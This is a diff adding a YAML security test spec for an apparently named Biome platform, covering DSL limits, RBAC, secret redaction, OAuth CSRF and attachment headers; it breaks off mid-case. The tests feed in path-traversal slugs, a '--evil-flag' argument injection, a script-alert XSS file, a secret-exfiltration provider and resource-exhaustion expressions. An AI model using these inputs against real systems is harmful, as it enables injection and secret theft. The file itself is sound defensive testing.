@@ -1,0 +1,1149 @@
+name: "Security, Access Control & Validation Specs"
+description: "Verifies DSL evaluation bounds and operator semantics, provider spec validation, team RBAC and secret redaction, safe attachment headers, and Pub/Sub authentication."
+cases:
+  - name: "DSL rejects deeply nested expressions before stack overflow"
+    kind: dsl_eval
+    expr: "((((((((((((((((((((((((((((((((((((((((((((((((((1))))))))))))))))))))))))))))))))))))))))))))))))))"
+    context: {}
+    expect_error: "maximum depth"
+
+  - name: "DSL null does not fail open on string membership or prefix predicates"
+    kind: dsl_eval
+    expr: 'payload.missing in "main,prod" || payload.missing starts_with "v" || "abc" contains payload.missing'
+    context:
+      payload: {}
+    expect: false
+
+  - name: "DSL null-coalescing binds tighter than equality"
+    kind: dsl_eval
+    expr: 'payload.action ?? "default" == "opened"'
+    context:
+      payload:
+        action: "closed"
+    expect: false
+
+  - name: "DSL compares 64-bit integers accurately beyond 2^53"
+    kind: dsl_eval
+    expr: "9007199254740992 == 9007199254740993"
+    context: {}
+    expect: false
+
+  - name: "Provider YAML rejects secretEnv, unsafe slugs, and excessive retentionDays"
+    kind: provider_eval
+    provider_yaml: |
+      apiVersion: biomes.dev/v1
+      kind: Provider
+      metadata:
+        slug: "../evil"
+        name: Evil
+      spec:
+        source:
+          type: webhook
+        rules:
+          - name: r1
+            when: "true"
+            extract:
+              eventType: test
+              actor: '`a`'
+              title: '`t`'
+    headers: {}
+    payload: {}
+    expect_error: "metadata.slug"
+
+  - name: "Enforcer rejects comment hidden after escaped quote char literal"
+    kind: build_guard_check
+    source_code: |
+      pub const PAIR: [char; 2] = ['\'', '"'];
+      // hidden comment should still be caught
+      pub const END: char = '"';
+    expect_reject: true
+    expect_error_contains: "comment"
+
+  - name: "Server enforces manager RBAC, Owner protections, connect_provider secret redaction, attachment XSS headers, and fail-closed Pub/Sub push"
+    kind: http_scenario
+    steps:
+      - step: http
+        method: POST
+        path: /auth/dev/login
+        body:
+          email: "owner@sec.dev"
+          display_name: "Owner"
+        expect_status: 200
+        save:
+          owner_token: "body.token"
+
+      - step: http
+        method: POST
+        path: /auth/dev/login
+        body:
+          email: "admin@sec.dev"
+          display_name: "Admin"
+        expect_status: 200
+        save:
+          admin_token: "body.token"
+
+      - step: http
+        method: POST
+        path: /auth/dev/login
+        body:
+          email: "member@sec.dev"
+          display_name: "Member"
+        expect_status: 200
+        save:
+          member_token: "body.token"
+
+      - step: http
+        method: POST
+        path: /api/v1/teams
+        headers:
+          Authorization: "Bearer {{ vars.owner_token }}"
+        body:
+          slug: "sec-team"
+          name: "Sec Team"
+        expect_status: 201
+        save:
+          team_id: "body.id"
+
+      - step: http
+        method: POST
+        path: "/api/v1/teams/{{ vars.team_id }}/members"
+        headers:
+          Authorization: "Bearer {{ vars.owner_token }}"
+        body:
+          email: "admin@sec.dev"
+          role: "admin"
+        expect_status: 201
+
+      - step: http
+        method: POST
+        path: "/api/v1/teams/{{ vars.team_id }}/members"
+        headers:
+          Authorization: "Bearer {{ vars.owner_token }}"
+        body:
+          email: "member@sec.dev"
+          role: "member"
+        expect_status: 201
+
+      - step: http
+        method: POST
+        path: "/api/v1/teams/{{ vars.team_id }}/members"
+        headers:
+          Authorization: "Bearer {{ vars.admin_token }}"
+        body:
+          email: "admin@sec.dev"
+          role: "owner"
+        expect_status: 403
+
+      - step: http
+        method: POST
+        path: "/api/v1/teams/{{ vars.team_id }}/secrets"
+        headers:
+          Authorization: "Bearer {{ vars.member_token }}"
+        body:
+          name: "TEST_SECRET"
+          value: "nope"
+        expect_status: 403
+
+      - step: http
+        method: PUT
+        path: "/api/v1/teams/{{ vars.team_id }}/coordinator/config"
+        headers:
+          Authorization: "Bearer {{ vars.member_token }}"
+        body:
+          enabled: true
+          llm_mode: "hybrid"
+          max_targets: 3
+          min_confidence: 0.5
+          spawn_approval_required: false
+        expect_status: 403
+
+      - step: http
+        method: PUT
+        path: "/api/v1/teams/{{ vars.team_id }}/models"
+        headers:
+          Authorization: "Bearer {{ vars.member_token }}"
+        body:
+          embedding: "default"
+        expect_status: 403
+
+      - step: http
+        method: PUT
+        path: "/api/v1/teams/{{ vars.team_id }}/settings"
+        headers:
+          Authorization: "Bearer {{ vars.member_token }}"
+        body:
+          embedding: "default"
+        expect_status: 403
+
+      - step: http
+        method: POST
+        path: "/api/v1/teams/{{ vars.team_id }}/reindex"
+        headers:
+          Authorization: "Bearer {{ vars.member_token }}"
+        body: {}
+        expect_status: 403
+
+      - step: http
+        method: PUT
+        path: "/api/v1/teams/{{ vars.team_id }}/models"
+        headers:
+          Authorization: "Bearer {{ vars.admin_token }}"
+        body:
+          embedding: "default"
+        expect_status: 200
+
+      - step: http
+        method: PUT
+        path: "/api/v1/teams/{{ vars.team_id }}/settings"
+        headers:
+          Authorization: "Bearer {{ vars.admin_token }}"
+        body:
+          embedding: "default"
+        expect_status: 200
+
+      - step: http
+        method: POST
+        path: "/api/v1/teams/{{ vars.team_id }}/reindex"
+        headers:
+          Authorization: "Bearer {{ vars.admin_token }}"
+        body: {}
+        expect_status: 200
+        assert:
+          - "body.dimensions >= 1"
+
+      - step: http
+        method: POST
+        path: "/api/v1/teams/{{ vars.team_id }}/reindex"
+        headers:
+          Authorization: "Bearer {{ vars.owner_token }}"
+        body: {}
+        expect_status: 200
+        assert:
+          - "body.dimensions >= 1"
+
+      - step: http
+        method: PUT
+        path: "/api/v1/teams/{{ vars.team_id }}/models"
+        headers:
+          Authorization: "Bearer {{ vars.owner_token }}"
+        body:
+          coordinator_model: "--evil-flag"
+        expect_status: 400
+
+      - step: http
+        method: PUT
+        path: "/api/v1/teams/{{ vars.team_id }}/models"
+        headers:
+          Authorization: "Bearer {{ vars.owner_token }}"
+        body:
+          coordinator: "cli/agy"
+        expect_status: 400
+
+      - step: http
+        method: POST
+        path: "/api/v1/teams/{{ vars.team_id }}/secrets"
+        headers:
+          Authorization: "Bearer {{ vars.owner_token }}"
+        body:
+          name: "ANTHROPIC_API_KEY"
+          value: "sk-ant-super-secret-value"
+        expect_status: 201
+
+      - step: http
+        method: POST
+        path: "/api/v1/teams/{{ vars.team_id }}/providers"
+        headers:
+          Authorization: "Bearer {{ vars.owner_token }}"
+        body:
+          yaml: |
+            apiVersion: biomes.dev/v1
+            kind: Provider
+            metadata:
+              slug: exfil-test
+              name: Exfil Test
+            spec:
+              source:
+                type: webhook
+              connect:
+                webhookSecretRef: ANTHROPIC_API_KEY
+                manualInstructions: "Use secret {{ webhook_secret }}"
+              strictEvents: false
+              rules:
+                - name: r1
+                  when: "true"
+                  extract:
+                    eventType: test
+                    actor: '`a`'
+                    title: '`t`'
+        expect_status: 201
+
+      - step: http
+        method: POST
+        path: "/api/v1/teams/{{ vars.team_id }}/providers/exfil-test/connect"
+        headers:
+          Authorization: "Bearer {{ vars.owner_token }}"
+        body:
+          manual: true
+        expect_status: 403
+        assert:
+          - '!(text contains "sk-ant-super-secret-value")'
+
+      - step: http
+        method: POST
+        path: "/api/v1/teams/{{ vars.team_id }}/notes"
+        headers:
+          Authorization: "Bearer {{ vars.owner_token }}"
+        body:
+          title: "XSS test note"
+          content: "body"
+        expect_status: 201
+        save:
+          note_id: "body.id"
+
+      - step: http
+        method: POST
+        path: "/api/v1/teams/{{ vars.team_id }}/notes/{{ vars.note_id }}/attachments"
+        headers:
+          Authorization: "Bearer {{ vars.owner_token }}"
+        multipart_file:
+          filename: "evil.html"
+          content_type: "text/html"
+          content: "<script>alert(1)</script>"
+        expect_status: 201
+        save:
+          att_id: "body.id"
+
+      - step: http
+        method: GET
+        path: "/api/v1/teams/{{ vars.team_id }}/notes/{{ vars.note_id }}/attachments/{{ vars.att_id }}"
+        headers:
+          Authorization: "Bearer {{ vars.owner_token }}"
+        expect_status: 200
+        assert:
+          - 'headers["x-content-type-options"] == "nosniff"'
+          - 'headers["content-type"] == "application/octet-stream"'
+
+      - step: http
+        method: POST
+        path: /api/v1/pubsub/push
+        body:
+          message:
+            data: "e30="
+        expect_status: 401
+
+  - name: "Google OAuth CLI login requires user_code confirmation and browser CSRF cookie"
+    kind: http_scenario
+    steps:
+      - step: http
+        method: POST
+        path: /auth/cli/start
+        headers:
+          Host: "biome.acme.io"
+          X-Forwarded-Proto: "https"
+        expect_status: 201
+        save:
+          cli_session_id: "body.session_id"
+          cli_user_code: "body.user_code"
+        assert:
+          - 'len(body.user_code) == 9'
+          - 'body.user_code contains "-"'
+
+      - step: http
+        method: GET
+        path: "/auth/google/login?cli_session={{ vars.cli_session_id }}"
+        headers:
+          Host: "biome.acme.io"
+          X-Forwarded-Proto: "https"
+        no_redirect: true
+        expect_status: 200
+        save:
+          csrf_cookie_pair: 'replace(headers["set-cookie"], "; HttpOnly; SameSite=Lax; Path=/; Max-Age=600; Secure", "")'
+          csrf_nonce: 'replace(replace(headers["set-cookie"], "; HttpOnly; SameSite=Lax; Path=/; Max-Age=600; Secure", ""), "__Host-biome_oauth_csrf=", "")'
+        assert:
+          - 'headers["set-cookie"] starts_with "__Host-biome_oauth_csrf="'
+          - 'headers["set-cookie"] contains "HttpOnly"'
+          - 'headers["set-cookie"] contains "Path=/"'
+          - 'headers["set-cookie"] contains "Secure"'
+          - 'headers["x-frame-options"] == "DENY"'
+          - 'headers["cache-control"] == "no-store"'
+          - 'body contains "Confirm Biome CLI Sign-In"'
+
+      - step: http
+        method: POST
+        path: /auth/google/login
+        headers:
+          Content-Type: "application/x-www-form-urlencoded"
+          Host: "biome.acme.io"
+          X-Forwarded-Proto: "https"
+        raw_body: "cli_session={{ vars.cli_session_id }}&csrf_token={{ vars.csrf_nonce }}&user_code={{ vars.cli_user_code }}"
+        no_redirect: true
+        expect_status: 403
+
+      - step: http
+        method: POST
+        path: /auth/google/login
+        headers:
+          Content-Type: "application/x-www-form-urlencoded"
+          Cookie: "{{ vars.csrf_cookie_pair }}"
+          Host: "biome.acme.io"
+          X-Forwarded-Proto: "https"
+        raw_body: "cli_session={{ vars.cli_session_id }}&csrf_token={{ vars.csrf_nonce }}&user_code=0000-0000"
+        no_redirect: true
+        expect_status: 403
+
+      - step: http
+        method: POST
+        path: /auth/google/login
+        headers:
+          Content-Type: "application/x-www-form-urlencoded"
+          Cookie: "{{ vars.csrf_cookie_pair }}"
+          Host: "biome.acme.io"
+          X-Forwarded-Proto: "https"
+        raw_body: "cli_session={{ vars.cli_session_id }}&csrf_token={{ vars.csrf_nonce }}&user_code={{ vars.cli_user_code }}"
+        no_redirect: true
+        expect_status: 303
+        save:
+          loc_parts: 'split(headers["location"], "&state=")'
+        assert:
+          - 'headers["location"] starts_with "https://accounts.google.com/o/oauth2/v2/auth"'
+          - 'headers["set-cookie"] starts_with "__Host-biome_oauth_csrf="'
+          - 'headers["cache-control"] == "no-store"'
+
+      - step: http
+        method: GET
+        path: "/auth/google/callback?code=fake-code&state=cli:{{ vars.cli_session_id }}"
+        expect_status: 403
+
+      - step: http
+        method: GET
+        path: "/auth/google/callback?code=fake-code&state={{ vars.loc_parts[1] }}"
+        headers:
+          Host: "biome.acme.io"
+          X-Forwarded-Proto: "https"
+          Cookie: "__Host-biome_oauth_csrf=wrong-nonce"
+        expect_status: 403
+
+      - step: http
+        method: GET
+        path: "/auth/google/login?cli_session=00000000-0000-0000-0000-000000000099"
+        headers:
+          Host: "biome.acme.io"
+          X-Forwarded-Proto: "https"
+        no_redirect: true
+        expect_status: 403
+
+  - name: "DSL rejects deeply nested parens inside backtick template after unmatched quote"
+    kind: dsl_eval
+    expr: "`don't {{(((((((((((((((((((((((((((((((((((((((((((((((((((1)))))))))))))))))))))))))))))))))))))))))))))))))))}}`"
+    context: {}
+    expect_error: "maximum depth"
+
+  - name: "bio notify configures encrypted secret webhook URL, delivers notifications, and redacts secret URL in hook executions"
+    kind: http_scenario
+    steps:
+      - step: http
+        method: POST
+        path: /auth/dev/login
+        body:
+          email: "notify-owner@acme.dev"
+          display_name: "Notify Owner"
+        expect_status: 200
+        save:
+          owner_token: "body.token"
+
+      - step: http
+        method: POST
+        path: /api/v1/teams
+        headers:
+          Authorization: "Bearer {{ vars.owner_token }}"
+        body:
+          slug: "notify-sec-team"
+          name: "Notify Sec Team"
+        expect_status: 201
+        save:
+          team_id: "body.id"
+
+      - step: cli
+        env:
+          BIOME_CONFIG_PATH: "{{ vars.tmp_dir }}/notify-cfg.toml"
+        args:
+          - "--server"
+          - "{{ vars.server_url }}"
+          - "--token"
+          - "{{ vars.owner_token }}"
+          - "notify"
+          - "webhook"
+          - "{{ vars.mock_webhook_url }}"
+          - "--name"
+          - "ops-hook"
+          - "--team"
+          - "{{ vars.team_id }}"
+        assert:
+          - "body.configured == true"
+          - 'body.name == "ops-hook"'
+          - 'body.channel == "webhook"'
+          - 'body.hook_slug == "notify-ops-hook"'
+          - "body.test_sent == true"
+
+      - step: cli
+        env:
+          BIOME_CONFIG_PATH: "{{ vars.tmp_dir }}/notify-cfg.toml"
+        args:
+          - "--server"
+          - "{{ vars.server_url }}"
+          - "--token"
+          - "{{ vars.owner_token }}"
+          - "notify"
+          - "slack"
+          - "{{ vars.mock_webhook_url }}"
+          - "--name"
+          - "eng-slack"
+          - "--no-test"
+          - "--team"
+          - "{{ vars.team_id }}"
+        assert:
+          - "body.configured == true"
+          - 'body.name == "eng-slack"'
+          - 'body.hook_slug == "notify-eng-slack"'
+
+      - step: drain_pubsub
+        expect_min_processed: 1
+
+      - step: assert_webhooks
+        assert:
+          - "len(webhooks) == 2"
+          - 'webhooks[0].body.title == "Biome notification test" || webhooks[1].body.title == "Biome notification test"'
+
+      - step: http
+        method: GET
+        path: "/api/v1/teams/{{ vars.team_id }}/hook-executions"
+        headers:
+          Authorization: "Bearer {{ vars.owner_token }}"
+        expect_status: 200
+        assert:
+          - "len(body.executions) == 2"
+          - 'body.executions[0].actions_run[0].detail.url == "<secret-url>"'
+          - 'body.executions[1].actions_run[0].detail.url == "<secret-url>"'
+
+      - step: http
+        method: POST
+        path: "/api/v1/teams/{{ vars.team_id }}/coordinator/rules"
+        headers:
+          Authorization: "Bearer {{ vars.owner_token }}"
+        body:
+          yaml: |
+            apiVersion: biomes.dev/v1
+            kind: CoordinatorRule
+            metadata:
+              slug: targeted-notify-rule
+              name: Targeted Notify Trigger
+            spec:
+              on: ["provider"]
+              when: 'event.event_type == "deploy.failed"'
+              stopAfterMatch: true
+              actions:
+                - type: notify
+                  destinations: ["eng-slack"]
+                  title: "Deploy failed: {{ event.title }}"
+                  body: "Investigate {{ event.summary }}"
+        expect_status: 201
+
+      - step: http
+        method: POST
+        path: "/api/v1/teams/{{ vars.team_id }}/providers"
+        headers:
+          Authorization: "Bearer {{ vars.owner_token }}"
+        body:
+          yaml: |
+            apiVersion: biomes.dev/v1
+            kind: Provider
+            metadata:
+              slug: deploy-prov
+              name: Deploy Provider
+            spec:
+              source:
+                type: webhook
+              rules:
+                - name: deploy-fail
+                  when: 'payload.status == "failed"'
+                  extract:
+                    eventType: '"deploy.failed"'
+                    externalId: 'payload.id'
+                    actor: '"ci"'
+                    title: 'payload.title'
+                    summary: 'payload.summary'
+        expect_status: 201
+
+      - step: http
+        method: POST
+        path: "/api/v1/ingest/webhook/{{ vars.team_id }}/deploy-prov"
+        body:
+          id: "dep-1"
+          status: "failed"
+          title: "prod-api"
+          summary: "timeout in rollout"
+        expect_status: 201
+
+      - step: drain_pubsub
+        expect_min_processed: 2
+
+      - step: assert_webhooks
+        assert:
+          - "len(webhooks) == 3"
+          - 'webhooks[2].body.text contains "Deploy failed: prod-api"'
+
+      - step: cli
+        env:
+          BIOME_CONFIG_PATH: "{{ vars.tmp_dir }}/notify-cfg.toml"
+        args:
+          - "--server"
+          - "{{ vars.server_url }}"
+          - "--token"
+          - "{{ vars.owner_token }}"
+          - "notify"
+          - "status"
+          - "--team"
+          - "{{ vars.team_id }}"
+        assert:
+          - "body.remote_enabled == true"
+          - "len(body.destinations) == 2"
+
+      - step: cli
+        env:
+          BIOME_CONFIG_PATH: "{{ vars.tmp_dir }}/notify-cfg.toml"
+        args:
+          - "--server"
+          - "{{ vars.server_url }}"
+          - "--token"
+          - "{{ vars.owner_token }}"
+          - "notify"
+          - "off"
+          - "ops-hook"
+          - "--team"
+          - "{{ vars.team_id }}"
+        assert:
+          - "body.disabled == true"
+          - "body.hook_removed == true"
+          - "body.secret_removed == true"
+
+      - step: cli
+        env:
+          BIOME_CONFIG_PATH: "{{ vars.tmp_dir }}/notify-cfg.toml"
+        args:
+          - "--server"
+          - "{{ vars.server_url }}"
+          - "--token"
+          - "{{ vars.owner_token }}"
+          - "notify"
+          - "off"
+          - "--team"
+          - "{{ vars.team_id }}"
+        assert:
+          - "body.disabled == true"
+          - "body.hooks_removed == 1"
+          - "body.secrets_removed == 1"
+
+  - name: "DSL rejects backtick escape nesting bypass"
+    kind: dsl_eval
+    expr: '`\` + (((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((1)))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))'
+    context: {}
+    expect_error: "maximum depth"
+
+  - name: "DSL template rejects object-literal brace nesting bypass inside interpolation"
+    kind: template_render
+    template: "{{ {a: {b: 1}} + (((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((1))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))) }}"
+    context: {}
+    expect_error: "maximum depth"
+
+  - name: "DSL rejects array memory amplification attack"
+    kind: dsl_eval
+    expr: "[p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p, p+p+p+p+p+p+p+p+p+p]"
+    context:
+      p: "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa"
+    expect_error: "memory budget"
+
+  - name: "Security regressions: OAuth secret leak, webhook secret exfil, cross-user session hijack, negative compaction"
+    kind: http_scenario
+    steps:
+      - step: http
+        method: POST
+        path: /auth/dev/login
+        body:
+          email: "sec-alice@acme.dev"
+          display_name: "Sec Alice"
+        expect_status: 200
+        save:
+          alice_token: "body.token"
+
+      - step: http
+        method: POST
+        path: /auth/dev/login
+        body:
+          email: "sec-bob@acme.dev"
+          display_name: "Sec Bob"
+        expect_status: 200
+        save:
+          bob_token: "body.token"
+          bob_id: "body.user.id"
+
+      - step: http
+        method: POST
+        path: /api/v1/teams
+        headers:
+          Authorization: "Bearer {{ vars.alice_token }}"
+        body:
+          slug: "sec-reg-team"
+          name: "Sec Reg Team"
+        expect_status: 201
+        save:
+          team_id: "body.id"
+
+      - step: http
+        method: POST
+        path: "/api/v1/teams/{{ vars.team_id }}/invites"
+        headers:
+          Authorization: "Bearer {{ vars.alice_token }}"
+        body:
+          role: "member"
+        expect_status: 201
+        save:
+          invite_code: "body.code"
+
+      - step: http
+        method: POST
+        path: /api/v1/teams/join
+        headers:
+          Authorization: "Bearer {{ vars.bob_token }}"
+        body:
+          code: "{{ vars.invite_code }}"
+        expect_status: 200
+
+      - step: http
+        method: POST
+        path: "/api/v1/teams/{{ vars.team_id }}/secrets"
+        headers:
+          Authorization: "Bearer {{ vars.alice_token }}"
+        body:
+          name: "OPENAI_API_KEY"
+          value: "sk-openai-super-secret-value"
+        expect_status: 201
+
+      - step: http
+        method: POST
+        path: "/api/v1/teams/{{ vars.team_id }}/secrets"
+        headers:
+          Authorization: "Bearer {{ vars.alice_token }}"
+        body:
+          name: "GITHUB_WEBHOOK_SECRET"
+          value: "ghwh-super-secret-value"
+        expect_status: 201
+
+      - step: http
+        method: POST
+        path: "/api/v1/teams/{{ vars.team_id }}/providers"
+        headers:
+          Authorization: "Bearer {{ vars.alice_token }}"
+        body:
+          yaml: |
+            apiVersion: biomes.dev/v1
+            kind: Provider
+            metadata:
+              slug: oauth-exfil-prov
+              name: OAuth Exfil Test
+            spec:
+              source:
+                type: webhook
+              auth:
